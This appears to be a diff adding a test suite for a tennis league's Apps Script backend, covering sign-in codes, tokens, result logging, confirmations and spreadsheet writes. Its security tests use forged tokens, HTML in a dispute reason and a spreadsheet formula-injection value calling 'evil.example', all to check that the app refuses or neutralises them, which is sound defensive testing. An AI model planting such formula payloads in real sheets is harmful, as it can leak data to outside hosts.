@@ -1,0 +1,320 @@
+// Tests for apps-script/Code.gs: sign-in, permissions, result rules, emails
+// and what gets written to the spreadsheet.
+import { test, describe, beforeEach } from 'node:test';
+import assert from 'node:assert/strict';
+import { createGas, seedLeague, signIn, codeFrom } from './gas-fake.mjs';
+import { validateScore } from '../../js/scoring.js';
+
+let clock, gas;
+const today = () => new Date(clock).toISOString().slice(0, 10);
+const daysAgo = (n) => new Date(clock - n * 864e5).toISOString().slice(0, 10);
+beforeEach(() => {
+  clock = Date.parse('2026-06-15T10:00:00Z');
+  gas = createGas({ now: () => clock });
+  seedLeague(gas);
+});
+const ok = (r) => { assert.equal(r.ok, true, r.error); return r.data; };
+const err = (r, re) => { assert.equal(r.ok, false, 'expected an error'); assert.match(r.error, re); return r; };
+const win = (token, extra = {}) => gas.call('submitResult', {
+  token, opponentId: 'oakfield', venue: 'home', matchDate: daysAgo(2), sets: [[6, 3], [6, 4]], ...extra
+});
+
+describe('sign in', () => {
+  test('a member gets a 6-digit code by email and can sign in with it', () => {
+    ok(gas.call('sendCode', { email: '  CAPTAIN.sutton@example.com' }));
+    assert.equal(gas.sent.length, 1);
+    assert.equal(gas.sent[0].to, 'captain.sutton@example.com');
+    const code = codeFrom(gas.sent[0]);
+    assert.match(code, /^\d{6}$/);
+    assert.match(gas.sent[0].htmlBody, new RegExp(code));
+    const s = ok(gas.call('verifyCode', { email: 'captain.sutton@example.com', code }));
+    assert.equal(s.email, 'captain.sutton@example.com');
+    assert.ok(s.expires > clock + 29 * 864e5);
+    const profile = ok(gas.call('getProfile', { token: s.token }));
+    assert.deepEqual(profile, { email: 'captain.sutton@example.com', fullName: 'Sam Sutton', role: 'captain',
+      teamId: 'sutton', teamName: 'Sutton Tennis Club', division: 'Division 1' });
+  });
+
+  test('someone not on the members list gets no email', () => {
+    const r = err(gas.call('sendCode', { email: 'stranger@example.com' }), /isn't on the league's members list/);
+    assert.equal(r.code, 'not_member');
+    assert.equal(gas.sent.length, 0);
+  });
+
+  test('a code works once, and only for its own email', () => {
+    ok(gas.call('sendCode', { email: 'captain.sutton@example.com' }));
+    const code = codeFrom(gas.sent[0]);
+    err(gas.call('verifyCode', { email: 'captain.oakfield@example.com', code }), /wrong or has expired/);
+    ok(gas.call('verifyCode', { email: 'captain.sutton@example.com', code }));
+    err(gas.call('verifyCode', { email: 'captain.sutton@example.com', code }), /wrong or has expired/);
+  });
+
+  test('codes expire after 10 minutes', () => {
+    ok(gas.call('sendCode', { email: 'captain.sutton@example.com' }));
+    clock += 11 * 60e3;
+    err(gas.call('verifyCode', { email: 'captain.sutton@example.com', code: codeFrom(gas.sent[0]) }), /wrong or has expired/);
+  });
+
+  test('five wrong guesses throw the code away', () => {
+    ok(gas.call('sendCode', { email: 'captain.sutton@example.com' }));
+    const code = codeFrom(gas.sent[0]);
+    const wrong = code === '000000' ? '111111' : '000000';
+    for (let i = 0; i < 4; i++) err(gas.call('verifyCode', { email: 'captain.sutton@example.com', code: wrong }), /wrong or has expired/);
+    err(gas.call('verifyCode', { email: 'captain.sutton@example.com', code: wrong }), /Too many wrong codes/);
+    err(gas.call('verifyCode', { email: 'captain.sutton@example.com', code }), /wrong or has expired/);
+  });
+
+  test('code emails are rate limited per address', () => {
+    ok(gas.call('sendCode', { email: 'captain.sutton@example.com' }));
+    err(gas.call('sendCode', { email: 'captain.sutton@example.com' }), /less than a minute ago/);
+    for (let i = 0; i < 4; i++) { clock += 61e3; ok(gas.call('sendCode', { email: 'captain.sutton@example.com' })); }
+    clock += 61e3;
+    err(gas.call('sendCode', { email: 'captain.sutton@example.com' }), /Too many codes/);
+    ok(gas.call('sendCode', { email: 'captain.oakfield@example.com' }));
+    clock += 3601e3;
+    ok(gas.call('sendCode', { email: 'captain.sutton@example.com' }));
+  });
+
+  test("sign-in codes stop before they use up the emails results need", () => {
+    gas.state.quota = 15;
+    err(gas.call('sendCode', { email: 'captain.sutton@example.com' }), /email allowance/);
+    assert.equal(gas.sent.length, 0);
+  });
+
+  test('a tampered, expired or foreign token is refused', () => {
+    const token = signIn(gas, 'captain.sutton@example.com');
+    ok(gas.call('listTeams', { token }));
+    const [payload, sig] = token.split('.');
+    const forged = Buffer.from(JSON.stringify({ e: 'captain.oakfield@example.com', x: clock + 1e9 })).toString('base64url');
+    for (const bad of [undefined, '', 'x', `${forged}.${sig}`, `${payload}.${sig.slice(0, -2)}AA`, `${payload}.`]) {
+      const r = err(gas.call('listTeams', { token: bad }), /sign-in has expired/);
+      assert.equal(r.code, 'auth');
+    }
+    const other = createGas({ now: () => clock });
+    seedLeague(other);
+    err(other.call('listTeams', { token }), /sign-in has expired/); // signed by a different spreadsheet's secret
+    clock += 31 * 864e5;
+    err(gas.call('listTeams', { token }), /sign-in has expired/);
+  });
+
+  test('removing someone from the Members tab locks them out at once', () => {
+    const token = signIn(gas, 'captain.sutton@example.com');
+    gas.sheet('Members').rows.splice(1, 1);
+    const r = err(gas.call('getLeague', { token }), /members list/);
+    assert.equal(r.code, 'auth');
+    assert.equal(ok(gas.call('getProfile', { token })), null);
+  });
+
+  test('signEveryoneOut invalidates every token', () => {
+    const token = signIn(gas, 'captain.sutton@example.com');
+    gas.context.signEveryoneOut();
+    err(gas.call('listTeams', { token }), /sign-in has expired/);
+  });
+
+  test('every data action needs a sign-in', () => {
+    for (const action of ['getLeague', 'listTeams', 'listResults', 'submitResult', 'respond', 'getProfile']) {
+      assert.equal(gas.call(action, {}).code, 'auth', action);
+    }
+    err(gas.call('setup'), /Unknown action/);
+    err(gas.call('constructor'), /Unknown action/);
+    err(gas.raw('not json'), /Bad request/);
+  });
+});
+
+describe('reading the league', () => {
+  test('league settings, seasons and teams', () => {
+    const token = signIn(gas, 'viewer@example.com');
+    assert.deepEqual(ok(gas.call('getLeague', { token })), { name: 'Sutton & District Tennis League', currentSeason: '2026', seasons: ['2026'] });
+    const teams = ok(gas.call('listTeams', { token }));
+    assert.deepEqual(teams.map((t) => t.name), ['Hillview Racquets', 'Oakfield LTC', 'Old Club', 'Riverside LTC', 'Sutton Tennis Club']);
+    assert.deepEqual(teams.find((t) => t.id === 'old').active, false);
+    assert.deepEqual(teams.find((t) => t.id === 'hillview').active, true);
+  });
+
+  test('results hide email addresses and void rows', () => {
+    const token = signIn(gas, 'captain.sutton@example.com');
+    const id = ok(win(token));
+    const viewer = signIn(gas, 'viewer@example.com');
+    const [r] = ok(gas.call('listResults', { token: viewer, season: '2026' }));
+    assert.deepEqual(Object.keys(r).sort(), ['awayTeamId', 'disputeReason', 'division', 'homeTeamId', 'id', 'matchDate',
+      'respondedAt', 'season', 'sets', 'status', 'submittedAt', 'winnerTeamId']);
+    assert.equal(JSON.stringify(r).includes('@'), false);
+    assert.equal(r.id, id);
+    assert.deepEqual(r.sets, [[6, 3], [6, 4]]);
+    gas.sheet('Results').rows[1][8] = 'void';
+    assert.deepEqual(ok(gas.call('listResults', { token: viewer, season: '2026' })), []);
+  });
+
+  test('an organiser correcting the score in the Sheet moves the win', () => {
+    const token = signIn(gas, 'captain.sutton@example.com');
+    ok(win(token));
+    gas.sheet('Results').rows[1][7] = '3-6, 4-6';
+    const [r] = ok(gas.call('listResults', { token, season: '2026' }));
+    assert.equal(r.winnerTeamId, 'oakfield');
+  });
+});
+
+describe('logging a result', () => {
+  let sutton;
+  beforeEach(() => { sutton = signIn(gas, 'captain.sutton@example.com'); gas.sent.length = 0; });
+
+  test('the winner logs it: saved as pending, losing captains emailed', () => {
+    const id = ok(win(sutton, { venue: 'away', sets: [[4, 6], [6, 3], [7, 10]] }));
+    const [row] = gas.sheet('Results').objects();
+    assert.equal(row['Result ID'], id);
+    assert.equal(row['Home team'], 'oakfield');
+    assert.equal(row['Away team'], 'sutton');
+    assert.equal(row.Winner, 'sutton');
+    assert.equal(row['Score (home first)'], '4-6, 6-3, 7-10');
+    assert.equal(row['Match date'], daysAgo(2));
+    assert.equal(row.Status, 'pending');
+    assert.equal(row['Submitted by'], 'captain.sutton@example.com');
+    assert.equal(row.Season, '2026');
+    assert.equal(gas.sent.length, 1);
+    assert.equal(gas.sent[0].to, 'captain.oakfield@example.com,vice.oakfield@example.com');
+    assert.equal(gas.sent[0].subject, 'Please confirm: Sutton Tennis Club beat Oakfield LTC');
+    assert.match(gas.sent[0].htmlBody, /Open the league site/);
+    assert.equal(gas.sheet('Email log').objects().at(-1).Outcome, 'sent');
+  });
+
+  test('the loser cannot log it, and the score decides who won', () => {
+    err(win(sutton, { sets: [[3, 6], [4, 6]] }), /That score is a win for Oakfield LTC/);
+    assert.equal(gas.sheet('Results').objects().length, 0);
+  });
+
+  test('viewers cannot log results', () => {
+    const viewer = signIn(gas, 'viewer@example.com');
+    err(win(viewer), /Only team captains/);
+  });
+
+  test('opponent, venue and date are checked', () => {
+    err(win(sutton, { opponentId: 'sutton' }), /own team/);
+    err(win(sutton, { opponentId: 'riverside' }), /different division/);
+    err(win(sutton, { opponentId: 'old' }), /valid opponent/);
+    err(win(sutton, { opponentId: 'nobody' }), /valid opponent/);
+    err(win(sutton, { venue: 'neutral' }), /home or away/);
+    err(win(sutton, { matchDate: '15/06/2026' }), /date the match was played/);
+    err(win(sutton, { matchDate: daysAgo(-3) }), /date the match was played/);
+    err(win(sutton, { matchDate: daysAgo(400) }), /date the match was played/);
+    ok(win(sutton, { matchDate: today() }));
+  });
+
+  test('bad scores are refused', () => {
+    err(win(sutton, { sets: [[6, 5], [6, 0]] }), /Set 1 score 6-5 isn't valid/);
+    err(win(sutton, { sets: [[6, 3], [4, 6]] }), /championship tiebreak/);
+    err(win(sutton, { sets: [[6, 3], [6, 4], [10, 2]] }), /No championship tiebreak/);
+    err(win(sutton, { sets: [[6, 3], [4, 6], [11, 7]] }), /first to 10, 2 points clear/);
+    err(win(sutton, { sets: [['6', 3], [6, 4]] }), /whole numbers/);
+    err(win(sutton, { sets: 'six-love' }), /scores for sets 1 and 2|whole numbers/);
+    err(win(sutton, { sets: null }), /scores for sets 1 and 2/);
+  });
+
+  test('the same fixture cannot be logged twice on one day', () => {
+    ok(win(sutton));
+    err(win(sutton, { venue: 'away', sets: [[3, 6], [4, 6]] }), /already been logged/);
+    ok(win(sutton, { matchDate: daysAgo(3) }));
+  });
+
+  test('ten results a day per team at most', () => {
+    for (let i = 0; i < 10; i++) ok(win(sutton, { matchDate: daysAgo(i + 1) }));
+    err(win(sutton, { matchDate: daysAgo(20) }), /10 results in the last 24 hours/);
+    clock += 864e5 + 1000;
+    ok(win(sutton, { matchDate: daysAgo(20) }));
+  });
+
+  test('a broken mailbox does not lose the result', () => {
+    gas.state.mailBroken = true;
+    ok(win(sutton));
+    assert.equal(gas.sheet('Results').objects().length, 1);
+    assert.match(gas.sheet('Email log').objects().at(-1).Outcome, /^error: Service invoked/);
+  });
+
+  test('a busy spreadsheet gives a clear message', () => {
+    gas.state.lockFree = false;
+    err(win(sutton), /busy/);
+  });
+});
+
+describe('confirming a result', () => {
+  let id, oak;
+  beforeEach(() => {
+    id = ok(win(signIn(gas, 'captain.sutton@example.com')));
+    oak = signIn(gas, 'captain.oakfield@example.com');
+    gas.sent.length = 0;
+  });
+
+  test('the losing captain confirms; the league and the winner are told', () => {
+    assert.equal(ok(gas.call('respond', { token: oak, resultId: id, decision: 'confirm' })), 'confirmed');
+    const [row] = gas.sheet('Results').objects();
+    assert.equal(row.Status, 'confirmed');
+    assert.equal(row['Responded by'], 'captain.oakfield@example.com');
+    assert.deepEqual(gas.sent.map((m) => m.to), ['league-secretary@example.com,results@example.com', 'captain.sutton@example.com']);
+    assert.equal(gas.sent[0].subject, 'Result confirmed: Sutton Tennis Club beat Oakfield LTC');
+    err(gas.call('respond', { token: oak, resultId: id, decision: 'dispute', reason: 'x' }), /already been confirmed/);
+  });
+
+  test('a dispute needs a reason, which reaches the league', () => {
+    err(gas.call('respond', { token: oak, resultId: id, decision: 'dispute', reason: '  ' }), /say what is wrong/);
+    ok(gas.call('respond', { token: oak, resultId: id, decision: 'dispute', reason: 'It was <b>6-2</b> in the 2nd' }));
+    const [row] = gas.sheet('Results').objects();
+    assert.equal(row.Status, 'disputed');
+    assert.equal(row['Dispute reason'], 'It was <b>6-2</b> in the 2nd');
+    assert.match(gas.sent[0].htmlBody, /It was &lt;b&gt;6-2&lt;\/b&gt; in the 2nd/);
+  });
+
+  test('only the losing team can respond', () => {
+    for (const email of ['captain.sutton@example.com', 'captain.hillview@example.com', 'viewer@example.com']) {
+      clock += 61e3; // past the one-code-a-minute limit
+      err(gas.call('respond', { token: signIn(gas, email), resultId: id, decision: 'confirm' }), /Only the losing team's captain/);
+    }
+    err(gas.call('respond', { token: oak, resultId: 'nope', decision: 'confirm' }), /not found/);
+    err(gas.call('respond', { token: oak, resultId: id, decision: 'approve' }), /confirm or dispute/);
+    assert.equal(gas.sheet('Results').objects()[0].Status, 'pending');
+  });
+});
+
+describe('spreadsheet safety', () => {
+  test('text from the website is never turned into a formula, number or date', () => {
+    const id = ok(win(signIn(gas, 'captain.sutton@example.com')));
+    const oak = signIn(gas, 'captain.oakfield@example.com');
+    ok(gas.call('respond', { token: oak, resultId: id, decision: 'dispute', reason: '=IMPORTXML("https://evil.example","//a")' }));
+    const cells = gas.sheet('Results').rows.flat().concat(gas.sheet('Email log').rows.flat());
+    assert.equal(cells.some((c) => c instanceof gas.Formula), false, 'no formulas');
+    assert.equal(gas.sheet('Results').rows.slice(1).flat().some((c) => c instanceof Date || typeof c === 'number'), false, 'no dates or numbers');
+    assert.equal(gas.sheet('Results').objects()[0]['Dispute reason'], '=IMPORTXML("https://evil.example","//a")');
+  });
+
+  test('setup is safe to run again and refuses an old-style sheet', () => {
+    gas.context.setup();
+    assert.equal(gas.sheet('Teams').objects().length, 5);
+    assert.equal(gas.sheet('Sheet1'), null);
+    const fresh = createGas();
+    fresh.sheets.insertSheet('Teams').appendRow(['teamId', 'name']);
+    assert.throws(() => fresh.context.setup(), /missing the columns: Team ID/);
+  });
+
+  test('the session secret lives in Script Properties, not the Sheet', () => {
+    const secret = gas.props.get('SESSION_SECRET');
+    assert.ok(secret && secret.length >= 64);
+    const everything = gas.sheets.getSheets().flatMap((s) => s.rows.flat()).join(' ');
+    assert.equal(everything.includes(secret), false);
+  });
+});
+
+test('server and website agree on every score', () => {
+  const values = [0, 1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14];
+  const sets = [];
+  for (const h of [0, 4, 5, 6, 7]) for (const a of [0, 4, 5, 6, 7]) sets.push([h, a]);
+  const tbs = [];
+  for (const h of values) for (const a of values) tbs.push([h, a]);
+  const outcome = (f) => { try { return f(); } catch (e) { return `error: ${e.message}`; } };
+  let checked = 0;
+  for (const s1 of sets) for (const s2 of sets) for (const third of [null, ...tbs]) {
+    const score = third ? [s1, s2, third] : [s1, s2];
+    const web = outcome(() => validateScore(score).winner);
+    const server = outcome(() => gas.context.scoreWinner(score));
+    assert.equal(server, web, JSON.stringify(score));
+    checked++;
+  }
+  assert.ok(checked > 100000);
+});
